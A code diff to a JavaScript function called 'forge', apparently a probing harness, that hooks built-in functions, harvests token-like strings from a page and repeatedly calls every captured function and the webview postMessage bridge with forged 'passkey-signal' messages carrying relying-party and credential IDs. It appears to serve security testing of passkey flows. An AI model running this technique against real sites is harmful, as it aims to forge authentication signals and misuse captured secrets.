@@ -174,10 +174,10 @@ async function forge(a, id) {
   try {
   // The positive control: a marker string handed to each hooked family must come out of the capture below, or the
   // forge could see nothing and its "no ask" would prove nothing.
-  const mark = k => 'MFMARK' + k + '0123456789abcdef';
+  const mark = k => 'MFMARK' + k + '0123456789abcdef', noop = () => 0;
   try {
-    mark('slice').slice(0); (() => 0).call(undefined, mark('call')); (() => 0).apply(undefined, [mark('apply')]);
-    Reflect.apply(() => 0, undefined, [mark('reflect')]); ({}).secret = mark('set');
+    mark('slice').slice(0); noop.call(undefined, mark('call')); noop.apply(undefined, [mark('apply')]);
+    Reflect.apply(noop, undefined, [mark('reflect')]); ({}).secret = mark('set');
     enc.encode(mark('encode')); new Blob([mark('blob')]);
   } catch (e) { control.error = String(e); }
   rep(id + '.s0', { hooked: true });
@@ -191,7 +191,7 @@ async function forge(a, id) {
   const uniq = [...new Set(cap.filter(s => s.length >= 8))], tokenish = s => /^[0-9a-zA-Z_-]{16,64}$/.test(s);
   const strings = [...uniq.filter(tokenish), ...uniq.filter(s => !tokenish(s))].slice(0, 200);
   for (const s of strings) lines.push(s + ' passkey-signal ' + location.origin + ' ' + JSON.stringify({ unknown: { rp: a.rp, id: a.cred } }), s + ' ' + lines[1]);
-  channels = [...new Set(fns)];
+  channels = [...new Set(fns)].filter(f => f !== noop);
   if (window.chrome && chrome.webview) channels.push(chrome.webview.postMessage.bind(chrome.webview));
   rep(id + '.s2', { channels: channels.length });
   for (const l of lines) for (const f of channels.slice(0, 200)) { if (tried >= 50000) break; try { Reflect.apply(f, undefined, [l]); } catch (e) { /* a captured function that is not a post */ } try { f(l); } catch (e) { /* likewise */ } tried += 2; }
